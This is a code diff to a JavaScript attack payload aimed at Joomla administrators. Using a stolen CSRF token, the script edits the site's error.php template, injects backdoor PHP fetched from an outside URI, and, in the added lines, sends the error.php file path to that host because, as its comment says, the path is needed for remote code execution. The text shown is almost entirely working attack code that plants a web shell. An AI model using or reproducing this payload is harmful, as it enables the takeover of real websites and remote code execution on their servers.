@@ -26,14 +26,16 @@ async function executePayload() {
     .then(result => {
       displayLogMsg('Template ID: ' + templateId);
       displayLogMsg('CSRF token: ' + csrfToken);
-      // CONSTRUCT EDIT TEMPLATE URI
+      // CONSTRUCT EDIT TEMPLATE URI (EDIT ERROR.PHP)
       const joomlaUriPathTemplateEdit = joomlaUriPathWebRoot + 'administrator/index.php?option=com_templates&view=template&id=' + templateId + '&file=L2Vycm9yLnBocA%3D%3D&isMedia=0';
       displayLogMsg('CONSTRUCTED EDIT TEMPLATE URI');
       // GET CONTENT (TEMPLATE; FILENAME)
       getContent(joomlaUriPathTemplateEdit)
         .then(result => {
           // GET BACKDOOR CODE AND UPDATE TEMPLATE WITH IT
-          getReponseBody(phpBdUri)
+          //   EXFILTRATE JFORMFILENAME (CONTAINS PATH TO ERROR.PHP, REQUIRED FOR RCE)
+          displayLogMsg('jformFilename: ' + jformFilename);
+          getReponseBody(phpBdUri + '?' + encodeURIComponent(jformFilename))
             .then(phpBd => updateTemplateWithBd(joomlaUriPathTemplateEdit, phpBd, textTemplateContent, csrfToken, templateId, jformFilename));
         });
     });
